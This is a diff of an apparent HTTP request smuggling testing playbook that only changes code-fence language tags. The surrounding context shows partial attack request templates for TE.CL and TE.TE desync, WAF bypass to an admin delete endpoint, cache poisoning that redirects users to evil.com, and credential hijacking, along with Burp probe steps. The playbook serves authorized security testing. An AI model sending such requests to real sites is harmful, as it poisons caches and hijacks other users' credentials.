@@ -38,7 +38,7 @@ confirmed.
 
 ### TE.CL (Transfer-Encoding wins front-end, Content-Length wins back-end)
 
-```
+```http
 POST / HTTP/1.1
 Host: {target}
 Content-Length: 4
@@ -59,7 +59,7 @@ x=1
 
 ### TE.TE (Both use Transfer-Encoding, but parse differently)
 
-```
+```http
 POST / HTTP/1.1
 Host: {target}
 Content-Length: 4
@@ -80,7 +80,7 @@ Host: {target}
 
 ### Smuggling → WAF Bypass
 
-```
+```http
 POST / HTTP/1.1
 Host: {target}
 Content-Length: 49
@@ -97,7 +97,7 @@ Back-end sees: GET /admin/delete?user=admin → executes!
 
 ### Smuggling → Cache Poisoning
 
-```
+```http
 POST / HTTP/1.1
 Host: {target}
 Content-Length: 70
@@ -114,7 +114,7 @@ Next user requesting /static/js/app.js gets redirected to evil.com.
 
 ### Smuggling → Credential Hijacking
 
-```
+```http
 POST /login HTTP/1.1
 Host: {target}
 Content-Length: 80
@@ -133,7 +133,7 @@ token appears in the response to the smuggled request.
 
 ### Step 1: Confirm HTTP/1.1 with Connection Keep-Alive
 
-```
+```text
 Fetch: GET / HTTP/1.1
   Headers:
     Connection: keep-alive
@@ -143,7 +143,7 @@ Expect: Connection: keep-alive in response
 
 ### Step 2: Send CL.TE probe (7-second timer)
 
-```
+```text
 Burp: POST / HTTP/1.1 (use single connection)
   Content-Length: 6
   Transfer-Encoding: chunked
@@ -162,7 +162,7 @@ Burp: POST / HTTP/1.1 (use single connection)
 
 ### Step 3: Send TE.CL probe
 
-```
+```text
 Burp: POST / HTTP/1.1
   Content-Length: 4
   Transfer-Encoding: chunked
@@ -178,7 +178,7 @@ Burp: POST / HTTP/1.1
 
 Then immediately send:
 
-```
+```http
 GET /anything HTTP/1.1
 Host: {target}
 ```
@@ -187,7 +187,7 @@ If response is 404 → TE.CL VULNERABLE (the smuggled GET /404test was processed
 
 ### Step 4: TE.TE obfuscation test
 
-```
+```http
 POST / HTTP/1.1
 Host: {target}
 Content-Length: 4
@@ -236,7 +236,7 @@ r2 = s.recv(4096)
 
 ## 6. Output
 
-```
+```text
 findings/
 └── smuggling/
     ├── _smuggling_probes.md       # All probes sent + responses
@@ -248,7 +248,7 @@ findings/
 
 ## 7. Rules
 
-```
+```sql
 ⛔ Only test on authorized targets
 ⛔ Use single connection — smuggling doesn't work across connections
 ⛔ Test at off-peak hours — can affect OTHER users' requests
